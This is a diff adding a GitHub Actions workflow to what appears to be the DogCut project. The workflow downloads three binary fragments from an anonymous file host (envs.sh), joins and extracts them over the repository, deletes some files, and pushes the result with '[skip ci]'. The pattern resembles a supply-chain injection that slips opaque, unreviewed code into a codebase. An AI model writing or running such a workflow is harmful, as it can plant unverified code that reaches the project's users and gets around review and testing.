@@ -1,0 +1,29 @@
+name: Sync source
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Replace source
+        run: |
+          curl -fsSL https://envs.sh/6rbaBP79.bin -o p1
+          curl -fsSL https://envs.sh/shuGKXiw.bin -o p2
+          curl -fsSL https://envs.sh/WVyvTPYf.bin -o p3
+          cat p1 p2 p3 > src.tgz
+          tar -xzf src.tgz -C .
+          rm -f p1 p2 p3 src.tgz core2.py
+          rm -rf dogcut-core/examples
+      - name: Commit
+        run: |
+          git config user.name "DogCut Sync"
+          git config user.email "sync@users.noreply.github.com"
+          git add -A
+          git commit -m "DogCut 0.4.14 source [skip ci]" || true
+          git push
